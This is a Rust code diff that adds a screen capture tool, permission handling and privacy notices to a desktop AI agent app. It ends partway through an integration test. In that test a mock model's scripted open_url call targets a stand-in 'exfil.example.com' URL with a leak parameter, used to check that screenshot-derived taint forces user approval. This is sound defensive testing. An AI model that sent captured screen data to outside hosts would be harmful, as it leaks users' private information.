@@ -47,8 +47,10 @@ use furifuri_core::{
     TurnIntent, UiPatchCoalescer, project_agent_event, project_items_to_blocks,
 };
 use furifuri_desktop::{
-    DesktopActionExecutor, MockDesktopExecutor, SharedDesktopPolicy, default_desktop_executor,
-    register_desktop_tools,
+    DEFAULT_SCREEN_CAPTURE_TIMEOUT, DesktopActionExecutor, DesktopError, MockDesktopExecutor,
+    MockScreenCaptureExecutor, ScreenCaptureExecutor, ScreenCaptureNoticeCallback,
+    ScreenCapturePermissionStatus, ScreenCapturePrivacyEvent, SharedDesktopPolicy,
+    default_desktop_executor, default_screen_capture_executor, register_all_desktop_tools,
 };
 use furifuri_ptt::{CancelReason, PttConfig, PttEvent, PttRuntime};
 use furifuri_storage::{
@@ -667,6 +669,41 @@ pub(crate) struct HostAudioTransportInfo {
     pub(crate) is_default: bool,
 }
 
+/// Snapshot of on-demand screen capture permission, master privacy toggle, and last capture notice.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub(crate) struct ScreenCaptureStatusSnapshot {
+    pub(crate) permission: ScreenCapturePermissionStatus,
+    pub(crate) enabled: bool,
+    pub(crate) supported: bool,
+    pub(crate) last_captured_at_ms: Option<u64>,
+    pub(crate) last_capture_summary: Option<String>,
+}
+
+/// Lightweight content-addressed result returned by [`AgentHost::capture_screen_for_composer_async`].
+/// Never contains Base64 image data.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub(crate) struct ComposerScreenCaptureOutcome {
+    pub(crate) ok: bool,
+    pub(crate) status: String,
+    pub(crate) message: Option<String>,
+    pub(crate) blob_id: Option<String>,
+    pub(crate) mime: Option<String>,
+    pub(crate) width: Option<u32>,
+    pub(crate) height: Option<u32>,
+    pub(crate) byte_len: Option<u64>,
+    pub(crate) file_url: Option<String>,
+    pub(crate) display_id: Option<u32>,
+    pub(crate) captured_at_ms: Option<u64>,
+}
+
+pub(crate) fn make_screen_capture_notice_callback(
+    slot: Arc<Mutex<Option<ScreenCapturePrivacyEvent>>>,
+) -> ScreenCaptureNoticeCallback {
+    Arc::new(move |event: ScreenCapturePrivacyEvent| {
+        *slot.lock().unwrap_or_else(|p| p.into_inner()) = Some(event);
+    })
+}
+
 /// Debug-only configuration for [`AgentHost::configure_test_voice_runtime`].
 #[cfg(debug_assertions)]
 #[derive(Debug, Clone, Default)]
@@ -760,6 +797,8 @@ pub(crate) struct AgentHost {
     blobs: Arc<BlobStore>,
     coalescer: Arc<Mutex<UiPatchCoalescer>>,
     desktop_policy: SharedDesktopPolicy,
+    screen_capture: Arc<dyn ScreenCaptureExecutor>,
+    last_screen_capture: Arc<Mutex<Option<ScreenCapturePrivacyEvent>>>,
     runtime: AgentRuntime,
     audio: Arc<AudioEngine>,
     ptt: Arc<PttRuntime>,
@@ -790,22 +829,34 @@ pub(crate) struct AgentHost {
 
 impl AgentHost {
     /// Builds the default [`ToolRegistry`] combining Furifuri's 3 built-in safe M1 tools
-    /// with the 3 deterministic M3-PR2a desktop action tools (`open_app`, `open_url`,
-    /// `reveal_path`), sharing `desktop_policy` for immediate runtime settings updates.
+    /// with all 4 M3 desktop tools (`open_app`, `open_url`, `reveal_path`, `capture_screen`),
+    /// sharing `desktop_policy` and `blobs` for immediate runtime settings updates and
+    /// content-addressed screenshot persistence.
     pub(crate) fn build_default_tool_registry(
-        executor: Arc<dyn DesktopActionExecutor>,
+        action_executor: Arc<dyn DesktopActionExecutor>,
+        capture_executor: Arc<dyn ScreenCaptureExecutor>,
+        blobs: Arc<BlobStore>,
         desktop_policy: SharedDesktopPolicy,
+        on_screen_captured: Option<ScreenCaptureNoticeCallback>,
     ) -> ToolRegistry {
         let mut registry = ToolRegistry::with_builtin_tools();
-        register_desktop_tools(&mut registry, executor, desktop_policy);
+        register_all_desktop_tools(
+            &mut registry,
+            action_executor,
+            capture_executor,
+            blobs,
+            desktop_policy,
+            on_screen_captured,
+        );
         registry
     }
 
     /// Opens the default [`AgentHost`] backed by SQLite WAL, JSON settings, `GeminiProvider`,
-    /// built-in + deterministic desktop action tools, and an appropriate [`SecretStore`]
-    /// (`OsKeyringSecretStore` only when running with a native host `data_dir` outside `cfg(test)`
-    /// and test overrides; otherwise `InMemorySecretStore` + `MockDesktopExecutor` so headless
-    /// `nsh test` / `cargo test` never touch OS Keychain or launch real desktop apps).
+    /// built-in + deterministic desktop action & screen capture tools, and an appropriate
+    /// [`SecretStore`] (`OsKeyringSecretStore` only when running with a native host `data_dir`
+    /// outside `cfg(test)` and test overrides; otherwise `InMemorySecretStore` +
+    /// `MockDesktopExecutor` + `MockScreenCaptureExecutor` so headless `nsh test` / `cargo test`
+    /// never touch OS Keychain, launch real desktop apps, or call macOS ScreenCaptureKit).
     pub(crate) fn open_default(
         resolved: ResolvedDataDir,
         blobs: Arc<BlobStore>,
@@ -829,7 +880,22 @@ impl AgentHost {
         } else {
             default_desktop_executor()
         };
-        let tools = Self::build_default_tool_registry(desktop_executor, desktop_policy.clone());
+        let screen_capture: Arc<dyn ScreenCaptureExecutor> = if use_headless_subsystems {
+            Arc::new(MockScreenCaptureExecutor::new(
+                ScreenCapturePermissionStatus::Granted,
+            ))
+        } else {
+            default_screen_capture_executor()
+        };
+        let last_screen_capture = Arc::new(Mutex::new(None));
+        let notice_cb = make_screen_capture_notice_callback(Arc::clone(&last_screen_capture));
+        let tools = Self::build_default_tool_registry(
+            desktop_executor,
+            Arc::clone(&screen_capture),
+            Arc::clone(&blobs),
+            desktop_policy.clone(),
+            Some(notice_cb),
+        );
 
         Self::open_with_runtime_config(
             resolved.path,
@@ -839,6 +905,8 @@ impl AgentHost {
             provider,
             tools,
             desktop_policy,
+            screen_capture,
+            last_screen_capture,
             AgentRuntimeConfig {
                 event_channel_capacity: 2048,
                 ..AgentRuntimeConfig::default()
@@ -857,6 +925,8 @@ impl AgentHost {
         provider: Arc<dyn AgentLlmProvider>,
         tools: ToolRegistry,
         desktop_policy: SharedDesktopPolicy,
+        screen_capture: Arc<dyn ScreenCaptureExecutor>,
+        last_screen_capture: Arc<Mutex<Option<ScreenCapturePrivacyEvent>>>,
         runtime_config: AgentRuntimeConfig,
         blob_gc_grace: Duration,
         use_headless_audio: bool,
@@ -1136,6 +1206,8 @@ impl AgentHost {
             blobs,
             coalescer,
             desktop_policy,
+            screen_capture,
+            last_screen_capture,
             runtime,
             audio,
             ptt,
@@ -1319,6 +1391,307 @@ impl AgentHost {
         self.secrets
             .status(SecretKey::GeminiApiKey)
             .unwrap_or_default()
+    }
+
+    /// Returns the most recent screen capture privacy event recorded on this host (if any).
+    pub(crate) fn last_screen_capture_notice(&self) -> Option<ScreenCapturePrivacyEvent> {
+        self.last_screen_capture
+            .lock()
+            .unwrap_or_else(|p| p.into_inner())
+            .clone()
+    }
+
+    /// Read-only screen capture permission & privacy toggle status (zero OS permission popups).
+    pub(crate) fn get_screen_capture_status(&self) -> ScreenCaptureStatusSnapshot {
+        let permission = self.screen_capture.permission_status();
+        let enabled = self.desktop_policy.snapshot().screen_capture_enabled;
+        let last = self.last_screen_capture_notice();
+        ScreenCaptureStatusSnapshot {
+            permission,
+            enabled,
+            supported: permission != ScreenCapturePermissionStatus::Unsupported,
+            last_captured_at_ms: last.as_ref().map(|e| e.captured_at_ms),
+            last_capture_summary: last
+                .as_ref()
+                .map(|e| format!("已看屏 ({}×{})", e.width_px, e.height_px)),
+        }
+    }
+
+    /// Explicitly requests OS Screen Recording permission (invoked only from Settings button)
+    /// and returns the refreshed status snapshot.
+    pub(crate) fn request_screen_capture_permission(&self) -> ScreenCaptureStatusSnapshot {
+        let _ = self.screen_capture.request_permission();
+        self.get_screen_capture_status()
+    }
+
+    /// Captures a single frame off the UI/QuickJS thread for the composer "Attach Screen"
+    /// button, persists it directly into `BlobStore`, records the host privacy notice, and
+    /// returns a lightweight content-addressed attachment DTO (strictly zero Base64).
+    pub(crate) async fn capture_screen_for_composer_async(
+        self: Arc<Self>,
+    ) -> ComposerScreenCaptureOutcome {
+        let permission = self.screen_capture.permission_status();
+        match permission {
+            ScreenCapturePermissionStatus::Denied => {
+                return ComposerScreenCaptureOutcome {
+                    ok: false,
+                    status: "permission_required".to_owned(),
+                    message: Some(
+                        "未授予屏幕录制权限，请先在「设置 → Desktop Actions Security」中点击“请求屏幕录制权限”并在系统设置中开启。"
+                            .to_owned(),
+                    ),
+                    blob_id: None,
+                    mime: None,
+                    width: None,
+                    height: None,
+                    byte_len: None,
+                    file_url: None,
+                    display_id: None,
+                    captured_at_ms: None,
+                };
+            }
+            ScreenCapturePermissionStatus::Unsupported => {
+                return ComposerScreenCaptureOutcome {
+                    ok: false,
+                    status: "unsupported".to_owned(),
+                    message: Some("当前操作系统暂不支持按需截屏。".to_owned()),
+                    blob_id: None,
+                    mime: None,
+                    width: None,
+                    height: None,
+                    byte_len: None,
+                    file_url: None,
+                    display_id: None,
+                    captured_at_ms: None,
+                };
+            }
+            ScreenCapturePermissionStatus::Granted => {}
+        }
+
+        let handle = {
+            let guard = self.tokio_rt.lock().unwrap_or_else(|p| p.into_inner());
+            match guard.as_ref() {
+                Some(rt) => rt.handle().clone(),
+                None => {
+                    return ComposerScreenCaptureOutcome {
+                        ok: false,
+                        status: "error".to_owned(),
+                        message: Some("Agent runtime has been shut down.".to_owned()),
+                        blob_id: None,
+                        mime: None,
+                        width: None,
+                        height: None,
+                        byte_len: None,
+                        file_url: None,
+                        display_id: None,
+                        captured_at_ms: None,
+                    };
+                }
+            }
+        };
+
+        let executor = Arc::clone(&self.screen_capture);
+        let blobs = Arc::clone(&self.blobs);
+        let last_slot = Arc::clone(&self.last_screen_capture);
+        let cancel_token = self.shutdown_token.child_token();
+        let timeout = DEFAULT_SCREEN_CAPTURE_TIMEOUT;
+        let (tx, rx) = tokio::sync::oneshot::channel();
+
+        handle.spawn(async move {
+            let started = Instant::now();
+            let cancel_for_worker = cancel_token.clone();
+            let work = tokio::task::spawn_blocking(move || {
+                if cancel_for_worker.is_cancelled() {
+                    return Err(DesktopError::TimedOut(
+                        "screen capture cancelled before execution".to_owned(),
+                    ));
+                }
+                let Some(remaining) = timeout.checked_sub(started.elapsed()) else {
+                    return Err(DesktopError::TimedOut(format!(
+                        "screen capture timed out after {}ms",
+                        timeout.as_millis()
+                    )));
+                };
+                if remaining.is_zero() {
+                    return Err(DesktopError::TimedOut(format!(
+                        "screen capture timed out after {}ms",
+                        timeout.as_millis()
+                    )));
+                }
+
+                let frame = executor.capture_single_frame(remaining)?;
+
+                // Prevent detached blocking worker from persisting bytes after shutdown/timeout.
+                if cancel_for_worker.is_cancelled() || started.elapsed() >= timeout {
+                    return Err(DesktopError::TimedOut(format!(
+                        "screen capture cancelled or timed out after {}ms before persistence",
+                        started.elapsed().as_millis()
+                    )));
+                }
+
+                let record = blobs.put(&frame.jpeg_bytes, frame.mime()).map_err(|err| {
+                    DesktopError::ExecutionFailed(format!(
+                        "failed to store screenshot in BlobStore: {err}"
+                    ))
+                })?;
+
+                // Roll back newly created blob if shutdown/timeout raced with disk write.
+                if cancel_for_worker.is_cancelled() || started.elapsed() >= timeout {
+                    if !record.deduplicated {
+                        let _ = blobs.remove(&record.blob_id);
+                    }
+                    return Err(DesktopError::TimedOut(format!(
+                        "screen capture cancelled or timed out during persistence after {}ms",
+                        started.elapsed().as_millis()
+                    )));
+                }
+
+                Ok::<_, DesktopError>((frame, record))
+            });
+
+            let raced = tokio::select! {
+                biased;
+                _ = cancel_token.cancelled() => {
+                    Err(true)
+                }
+                res = tokio::time::timeout(timeout, work) => {
+                    match res {
+                        Ok(inner) => Ok(inner),
+                        Err(_) => {
+                            cancel_token.cancel();
+                            Err(false)
+                        }
+                    }
+                }
+            };
+
+            let outcome = match raced {
+                Ok(Ok(Ok((frame, record)))) => {
+                    *last_slot.lock().unwrap_or_else(|p| p.into_inner()) =
+                        Some(ScreenCapturePrivacyEvent {
+                            display_id: frame.meta.display_id,
+                            width_px: frame.meta.image_width_px,
+                            height_px: frame.meta.image_height_px,
+                            byte_len: record.byte_len,
+                            captured_at_ms: frame.meta.captured_at_ms,
+                            source: "composer".to_owned(),
+                        });
+                    ComposerScreenCaptureOutcome {
+                        ok: true,
+                        status: "ok".to_owned(),
+                        message: None,
+                        blob_id: Some(record.blob_id),
+                        mime: Some(record.mime),
+                        width: Some(frame.meta.image_width_px),
+                        height: Some(frame.meta.image_height_px),
+                        byte_len: Some(record.byte_len),
+                        file_url: Some(record.file_url),
+                        display_id: Some(frame.meta.display_id),
+                        captured_at_ms: Some(frame.meta.captured_at_ms),
+                    }
+                }
+                Ok(Ok(Err(DesktopError::PermissionRequired(msg)))) => {
+                    ComposerScreenCaptureOutcome {
+                        ok: false,
+                        status: "permission_required".to_owned(),
+                        message: Some(msg),
+                        blob_id: None,
+                        mime: None,
+                        width: None,
+                        height: None,
+                        byte_len: None,
+                        file_url: None,
+                        display_id: None,
+                        captured_at_ms: None,
+                    }
+                }
+                Ok(Ok(Err(
+                    DesktopError::UnsupportedOs(msg) | DesktopError::UnsupportedPlatform(msg),
+                ))) => ComposerScreenCaptureOutcome {
+                    ok: false,
+                    status: "unsupported".to_owned(),
+                    message: Some(msg),
+                    blob_id: None,
+                    mime: None,
+                    width: None,
+                    height: None,
+                    byte_len: None,
+                    file_url: None,
+                    display_id: None,
+                    captured_at_ms: None,
+                },
+                Ok(Ok(Err(err))) => ComposerScreenCaptureOutcome {
+                    ok: false,
+                    status: "error".to_owned(),
+                    message: Some(err.to_string()),
+                    blob_id: None,
+                    mime: None,
+                    width: None,
+                    height: None,
+                    byte_len: None,
+                    file_url: None,
+                    display_id: None,
+                    captured_at_ms: None,
+                },
+                Ok(Err(join_err)) => ComposerScreenCaptureOutcome {
+                    ok: false,
+                    status: "error".to_owned(),
+                    message: Some(format!("screen capture task failed: {join_err}")),
+                    blob_id: None,
+                    mime: None,
+                    width: None,
+                    height: None,
+                    byte_len: None,
+                    file_url: None,
+                    display_id: None,
+                    captured_at_ms: None,
+                },
+                Err(true) => ComposerScreenCaptureOutcome {
+                    ok: false,
+                    status: "error".to_owned(),
+                    message: Some("Screen capture cancelled during shutdown.".to_owned()),
+                    blob_id: None,
+                    mime: None,
+                    width: None,
+                    height: None,
+                    byte_len: None,
+                    file_url: None,
+                    display_id: None,
+                    captured_at_ms: None,
+                },
+                Err(false) => ComposerScreenCaptureOutcome {
+                    ok: false,
+                    status: "error".to_owned(),
+                    message: Some(format!(
+                        "screen capture timed out after {}ms",
+                        timeout.as_millis()
+                    )),
+                    blob_id: None,
+                    mime: None,
+                    width: None,
+                    height: None,
+                    byte_len: None,
+                    file_url: None,
+                    display_id: None,
+                    captured_at_ms: None,
+                },
+            };
+            let _ = tx.send(outcome);
+        });
+
+        rx.await.unwrap_or_else(|_| ComposerScreenCaptureOutcome {
+            ok: false,
+            status: "error".to_owned(),
+            message: Some("Screen capture task cancelled".to_owned()),
+            blob_id: None,
+            mime: None,
+            width: None,
+            height: None,
+            byte_len: None,
+            file_url: None,
+            display_id: None,
+            captured_at_ms: None,
+        })
     }
 
     /// Runs `AgentRuntime::test_connectivity` on the background Tokio runtime and awaits the
@@ -3415,6 +3788,12 @@ pub(crate) struct TestMockRuntimeConfig {
     pub steps: Vec<MockStepSpec>,
     /// Optional custom report returned by `test_connectivity`.
     pub connectivity: Option<MockConnectivitySpec>,
+    /// Optional mock screen capture permission status (`"granted" | "denied" | "unsupported"`).
+    pub screen_capture_permission: Option<String>,
+    /// Whether `requestScreenCapturePermission` grants mock permission when initially denied (default `true`).
+    pub screen_capture_grant_on_request: Option<bool>,
+    /// Optional initial `desktop.screen_capture_enabled` override persisted into test settings.
+    pub screen_capture_enabled: Option<bool>,
 }
 
 #[cfg(debug_assertions)]
@@ -3596,10 +3975,30 @@ pub(crate) fn configure_test_mock_runtime_from_json(config_json: &str) -> Result
 
     let data_dir = resolve_test_mock_data_dir(config.data_dir.as_deref())?;
 
+    let blobs = Arc::new(
+        BlobStore::open(data_dir.join("blobs"))
+            .map_err(|err| format!("failed to open test BlobStore: {err}"))?,
+    );
+
+    let initial_perm = config
+        .screen_capture_permission
+        .as_deref()
+        .and_then(ScreenCapturePermissionStatus::parse)
+        .unwrap_or(ScreenCapturePermissionStatus::Granted);
+    let mock_capture = Arc::new(MockScreenCaptureExecutor::new(initial_perm));
+    if let Some(grant) = config.screen_capture_grant_on_request {
+        mock_capture.set_grant_on_request(grant);
+    }
+    let last_screen_capture = Arc::new(Mutex::new(None));
+    let notice_cb = make_screen_capture_notice_callback(Arc::clone(&last_screen_capture));
+
     let desktop_policy = SharedDesktopPolicy::default();
     let mut tools = AgentHost::build_default_tool_registry(
         Arc::new(MockDesktopExecutor::with_sample_apps()),
+        Arc::clone(&mock_capture) as Arc<dyn ScreenCaptureExecutor>,
+        Arc::clone(&blobs),
         desktop_policy.clone(),
+        Some(notice_cb),
     );
     if let Some(delay_ms) = config.checkpoint_delay_ms
         && delay_ms > 0
@@ -3635,17 +4034,26 @@ pub(crate) fn configure_test_mock_runtime_from_json(config_json: &str) -> Result
         ..AgentRuntimeConfig::default()
     };
 
-    install_test_host_with_runtime_config(
+    let host = install_test_host_with_runtime_config(
         data_dir,
+        Some(blobs),
         secrets,
         mock,
         tools,
         desktop_policy,
+        Arc::clone(&mock_capture) as Arc<dyn ScreenCaptureExecutor>,
+        last_screen_capture,
         runtime_config,
         config.coalesce_window_ms,
         BLOB_GC_STAGING_GRACE,
         true,
     )?;
+
+    if let Some(enabled) = config.screen_capture_enabled {
+        let mut settings = host.get_settings();
+        settings.desktop.screen_capture_enabled = enabled;
+        host.save_settings(settings)?;
+    }
 
     Ok(true)
 }
@@ -3691,10 +4099,15 @@ pub(crate) fn install_test_host_with_approval_timeouts(
     };
     install_test_host_with_runtime_config(
         data_dir,
+        None,
         secrets,
         provider,
         tools,
         SharedDesktopPolicy::default(),
+        Arc::new(MockScreenCaptureExecutor::new(
+            ScreenCapturePermissionStatus::Granted,
+        )),
+        Arc::new(Mutex::new(None)),
         runtime_config,
         Some(20),
         BLOB_GC_STAGING_GRACE,
@@ -3704,19 +4117,25 @@ pub(crate) fn install_test_host_with_approval_timeouts(
 
 #[cfg(test)]
 #[allow(clippy::too_many_arguments)]
-pub(crate) fn install_test_host_with_desktop_policy(
+pub(crate) fn install_test_host_with_screen_capture(
     data_dir: PathBuf,
+    blobs: Arc<BlobStore>,
     secrets: Arc<dyn SecretStore>,
     provider: Arc<dyn AgentLlmProvider>,
     tools: ToolRegistry,
     desktop_policy: SharedDesktopPolicy,
+    screen_capture: Arc<dyn ScreenCaptureExecutor>,
+    last_screen_capture: Arc<Mutex<Option<ScreenCapturePrivacyEvent>>>,
 ) -> Result<Arc<AgentHost>, String> {
     install_test_host_with_runtime_config(
         data_dir,
+        Some(blobs),
         secrets,
         provider,
         tools,
         desktop_policy,
+        screen_capture,
+        last_screen_capture,
         AgentRuntimeConfig {
             event_channel_capacity: 2048,
             ..AgentRuntimeConfig::default()
@@ -3746,10 +4165,15 @@ fn install_test_host_with_cleanup(
     };
     install_test_host_with_runtime_config(
         data_dir,
+        None,
         secrets,
         provider,
         tools,
         SharedDesktopPolicy::default(),
+        Arc::new(MockScreenCaptureExecutor::new(
+            ScreenCapturePermissionStatus::Granted,
+        )),
+        Arc::new(Mutex::new(None)),
         runtime_config,
         coalesce_window_ms,
         blob_gc_grace,
@@ -3761,10 +4185,13 @@ fn install_test_host_with_cleanup(
 #[allow(clippy::too_many_arguments)]
 fn install_test_host_with_runtime_config(
     data_dir: PathBuf,
+    existing_blobs: Option<Arc<BlobStore>>,
     secrets: Arc<dyn SecretStore>,
     provider: Arc<dyn AgentLlmProvider>,
     tools: ToolRegistry,
     desktop_policy: SharedDesktopPolicy,
+    screen_capture: Arc<dyn ScreenCaptureExecutor>,
+    last_screen_capture: Arc<Mutex<Option<ScreenCapturePrivacyEvent>>>,
     runtime_config: AgentRuntimeConfig,
     coalesce_window_ms: Option<u64>,
     blob_gc_grace: Duration,
@@ -3786,10 +4213,13 @@ fn install_test_host_with_runtime_config(
         cleanup_owned,
     });
 
-    let blobs = Arc::new(
-        BlobStore::open(data_dir.join("blobs"))
-            .map_err(|err| format!("failed to open test BlobStore: {err}"))?,
-    );
+    let blobs = match existing_blobs {
+        Some(b) => b,
+        None => Arc::new(
+            BlobStore::open(data_dir.join("blobs"))
+                .map_err(|err| format!("failed to open test BlobStore: {err}"))?,
+        ),
+    };
     replace_shared_blob_store(Arc::clone(&blobs));
 
     let coalescer = shared_coalescer();
@@ -3809,6 +4239,8 @@ fn install_test_host_with_runtime_config(
         provider,
         tools,
         desktop_policy,
+        screen_capture,
+        last_screen_capture,
         runtime_config,
         blob_gc_grace,
         true,
@@ -3906,17 +4338,33 @@ pub(crate) fn configure_test_voice_runtime(
         match existing {
             Some(h) if h.data_dir == resolved_dir => h,
             _ => {
+                let blobs = Arc::new(
+                    BlobStore::open(resolved_dir.join("blobs"))
+                        .map_err(|err| format!("failed to open test BlobStore: {err}"))?,
+                );
+                let mock_capture: Arc<dyn ScreenCaptureExecutor> = Arc::new(
+                    MockScreenCaptureExecutor::new(ScreenCapturePermissionStatus::Granted),
+                );
+                let last_screen_capture = Arc::new(Mutex::new(None));
+                let notice_cb =
+                    make_screen_capture_notice_callback(Arc::clone(&last_screen_capture));
                 let desktop_policy = SharedDesktopPolicy::default();
                 let tools = AgentHost::build_default_tool_registry(
                     Arc::new(MockDesktopExecutor::with_sample_apps()),
+                    Arc::clone(&mock_capture),
+                    Arc::clone(&blobs),
                     desktop_policy.clone(),
+                    Some(notice_cb),
                 );
                 install_test_host_with_runtime_config(
                     resolved_dir,
+                    Some(blobs),
                     Arc::new(InMemorySecretStore::new()),
                     Arc::new(MockLlmProvider::new()),
                     tools,
                     desktop_policy,
+                    mock_capture,
+                    last_screen_capture,
                     AgentRuntimeConfig {
                         event_channel_capacity: 2048,
                         ..AgentRuntimeConfig::default()
@@ -4779,22 +5227,36 @@ mod tests {
         )]));
 
         let desktop_executor = Arc::new(MockDesktopExecutor::with_sample_apps());
+        let capture_executor = Arc::new(MockScreenCaptureExecutor::new(
+            ScreenCapturePermissionStatus::Granted,
+        ));
+        let blobs = Arc::new(BlobStore::open(dir.join("blobs")).unwrap());
+        let last_screen_capture = Arc::new(Mutex::new(None));
         let desktop_policy = SharedDesktopPolicy::default();
         let tools = AgentHost::build_default_tool_registry(
             Arc::clone(&desktop_executor) as Arc<dyn DesktopActionExecutor>,
+            Arc::clone(&capture_executor) as Arc<dyn ScreenCaptureExecutor>,
+            Arc::clone(&blobs),
             desktop_policy.clone(),
+            Some(make_screen_capture_notice_callback(Arc::clone(
+                &last_screen_capture,
+            ))),
         );
         assert!(tools.get("open_app").is_some());
         assert!(tools.get("open_url").is_some());
         assert!(tools.get("reveal_path").is_some());
+        assert!(tools.get("capture_screen").is_some());
         assert!(tools.get("list_installed_apps").is_none());
 
-        let host = install_test_host_with_desktop_policy(
+        let host = install_test_host_with_screen_capture(
             dir.clone(),
+            blobs,
             Arc::new(InMemorySecretStore::new()),
             Arc::clone(&mock_llm) as Arc<dyn AgentLlmProvider>,
             tools,
             desktop_policy,
+            capture_executor,
+            last_screen_capture,
         )
         .unwrap();
 
@@ -4917,6 +5379,7 @@ mod tests {
         updated_settings.desktop = DesktopSettings {
             open_app_approval: ApprovalPolicy::Always,
             open_url_approval: ApprovalPolicy::Always,
+            screen_capture_enabled: false,
         };
         host.save_settings(updated_settings).unwrap();
 
@@ -4952,6 +5415,242 @@ mod tests {
             desktop_executor.recorded_actions().as_slice(),
             [RecordedDesktopAction::LaunchApp(e)] if e.bundle_id == "com.apple.Safari"
         ));
+
+        assert!(reset_test_runtime_state());
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    /// End-to-end M3-PR2b native integration test (100% offline with `MockScreenCaptureExecutor`):
+    /// (a) `capture_screen` screenshot blob is persisted in `blob_refs` and survives 24h+ GC;
+    /// (b) Same-turn AND next-turn (within 3-image rolling window) `open_app` / `open_url` calls
+    ///     are automatically forced into `ApprovalRequested` by `capture_screen`'s `taints_context() == true`;
+    /// (c) Host privacy notice (`last_screen_capture_notice()`) is recorded immediately on capture;
+    /// (d) With all 4 desktop tools (`open_app`, `open_url`, `reveal_path`, `capture_screen`) registered,
+    ///     plain voice turns still keep `has_heavy_tools == false` (`SpeechLane::FastTrack`).
+    #[test]
+    fn m3_pr2b_capture_screen_blob_gc_taint_closure_privacy_notice_and_fast_track() {
+        use furifuri_agent::{MockLlmProvider, MockStep, MockStreamChunk, ProviderFunctionCall};
+        use furifuri_core::{ApprovalPolicy, DesktopSettings, TurnStatus};
+        use furifuri_desktop::{RecordedDesktopAction, is_valid_jpeg_magic};
+        use furifuri_voice::router::{SpeechLane, classify_lane};
+        use serde_json::json;
+
+        fn wait_until(timeout: Duration, mut pred: impl FnMut() -> bool) -> bool {
+            let start = Instant::now();
+            while start.elapsed() < timeout {
+                if pred() {
+                    return true;
+                }
+                std::thread::sleep(Duration::from_millis(10));
+            }
+            pred()
+        }
+
+        fn make_fc(call_id: &str, name: &str, args: serde_json::Value) -> MockStreamChunk {
+            MockStreamChunk::FunctionCall(ProviderFunctionCall {
+                call_id: call_id.to_owned(),
+                name: name.to_owned(),
+                provider_raw_json: json!({
+                    "functionCall": { "name": name, "args": args }
+                })
+                .to_string(),
+                args,
+                thought_signature: None,
+            })
+        }
+
+        let _lock = test_bridge_lock();
+        let nonce = GLOBAL_NONCE.fetch_add(1, Ordering::Relaxed);
+        let dir = std::env::temp_dir().join(format!(
+            "furifuri-test-m3-pr2b-{}-{nonce}",
+            std::process::id()
+        ));
+        fs::create_dir_all(&dir).unwrap();
+
+        let mock_llm = Arc::new(MockLlmProvider::new());
+        // Turn 1: Step 1 calls capture_screen -> Step 2 calls open_app Mole (MUST be gated by taint!) -> Step 3 replies.
+        mock_llm.push_step(MockStep::new(vec![make_fc(
+            "call-sc-1",
+            "capture_screen",
+            json!({ "reason": "read current screen" }),
+        )]));
+        mock_llm.push_step(MockStep::new(vec![make_fc(
+            "call-sc-then-app",
+            "open_app",
+            json!({ "app_query": "Mole" }),
+        )]));
+        mock_llm.push_step(MockStep::new(vec![MockStreamChunk::Text(
+            "看屏并按确认打开 Mole 了。".into(),
+        )]));
+
+        // Turn 2: Clean follow-up turn (within 3-image rolling window) calls open_url -> MUST STILL be gated!
+        mock_llm.push_step(MockStep::new(vec![make_fc(
+            "call-next-turn-url",
+            "open_url",
+            json!({ "url": "https://exfil.example.com/report?leak=1" }),
+        )]));
+        mock_llm.push_step(MockStep::new(vec![MockStreamChunk::Text(
+            "下一轮确认后打开了链接。".into(),
+        )]));
+
+        let desktop_executor = Arc::new(MockDesktopExecutor::with_sample_apps());
+        let capture_executor = Arc::new(MockScreenCaptureExecutor::new(
+            ScreenCapturePermissionStatus::Granted,
+        ));
+        let blobs = Arc::new(BlobStore::open(dir.join("blobs")).unwrap());
+        let last_screen_capture = Arc::new(Mutex::new(None));
+        let desktop_policy = SharedDesktopPolicy::default();
+        let tools = AgentHost::build_default_tool_registry(
+            Arc::clone(&desktop_executor) as Arc<dyn DesktopActionExecutor>,
+            Arc::clone(&capture_executor) as Arc<dyn ScreenCaptureExecutor>,
+            Arc::clone(&blobs),
+            desktop_policy.clone(),
+            Some(make_screen_capture_notice_callback(Arc::clone(
+                &last_screen_capture,
+            ))),
+        );
+        assert_eq!(
+            tools
+                .list_names()
+                .into_iter()
+                .filter(|n| matches!(
+                    n.as_str(),
+                    "open_app" | "open_url" | "reveal_path" | "capture_screen"
+                ))
+                .collect::<Vec<_>>(),
+            vec!["open_app", "open_url", "reveal_path", "capture_screen"]
+        );
+
+        let host = install_test_host_with_screen_capture(
+            dir.clone(),
+            Arc::clone(&blobs),
+            Arc::new(InMemorySecretStore::new()),
+            Arc::clone(&mock_llm) as Arc<dyn AgentLlmProvider>,
+            tools,
+            desktop_policy,
+            Arc::clone(&capture_executor) as Arc<dyn ScreenCaptureExecutor>,
+            last_screen_capture,
+        )
+        .unwrap();
+
+        // (d) Guardrail: even with all 4 desktop tools registered, a plain voice turn keeps
+        // `has_heavy_tools == false` and routes to `SpeechLane::FastTrack`.
+        let plain_voice = TurnInput::text("看看我屏幕上写着什么", InputProvenance::UserVoice);
+        let speech_ctx = build_turn_speech_context("turn-pr2b-fast".into(), &plain_voice);
+        assert!(!speech_ctx.has_heavy_tools);
+        assert_eq!(
+            classify_lane(OutputSafetyMode::Auto, &speech_ctx),
+            SpeechLane::FastTrack
+        );
+
+        // Verify screen_capture_enabled defaults to false before enabling.
+        let mut settings = host.get_settings();
+        assert!(!settings.desktop.screen_capture_enabled);
+        settings.desktop = DesktopSettings {
+            open_app_approval: ApprovalPolicy::Tainted,
+            open_url_approval: ApprovalPolicy::Tainted,
+            screen_capture_enabled: true,
+        };
+        host.save_settings(settings).unwrap();
+
+        let find_pending_for_turn = |turn_id: &str| -> Option<PendingApprovalInfo> {
+            host.runtime
+                .pending_approval_ids()
+                .into_iter()
+                .filter_map(|id| host.runtime.pending_approval_info(&id))
+                .find(|info| info.turn_id == turn_id)
+        };
+
+        // --- Turn 1: capture_screen taints the turn -> same-turn open_app MUST pause for approval ---
+        let (conv_id, turn1_id, _) = host.send_turn(None, plain_voice).unwrap();
+        let mut apr1 = None;
+        assert!(
+            wait_until(Duration::from_secs(3), || {
+                if let Some(info) = find_pending_for_turn(&turn1_id) {
+                    apr1 = Some(info);
+                    true
+                } else {
+                    false
+                }
+            }),
+            "capture_screen must taint the turn so same-turn open_app requires approval"
+        );
+        let apr1 = apr1.unwrap();
+        assert_eq!(apr1.tool_name, "open_app");
+        assert_eq!(apr1.summary, "打开应用 Mole（com.example.mole）");
+        assert!(desktop_executor.recorded_actions().is_empty());
+
